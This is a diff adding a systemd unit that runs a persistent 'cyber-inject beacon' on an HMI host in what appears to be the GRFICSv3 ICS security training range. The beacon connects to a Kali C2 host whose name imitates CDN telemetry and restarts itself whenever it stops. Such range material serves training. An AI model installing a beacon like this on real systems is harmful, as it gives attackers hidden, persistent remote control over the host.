@@ -1,0 +1,14 @@
+# Same always-on training beacon as the Docker image (see
+# scadalts/supervisord.conf): idle unless Kali's C2 listener queues a command.
+[Unit]
+Description=GRFICSv3 HMI cyber-inject beacon
+After=network-online.target
+Wants=network-online.target
+
+[Service]
+ExecStart=/usr/bin/python3 /opt/cyber_injects/beacon_client.py --c2-host 192.168.90.6 --c2-name cdn-telemetry.example. --target-host 192.168.95.2
+Restart=always
+RestartSec=5
+
+[Install]
+WantedBy=multi-user.target
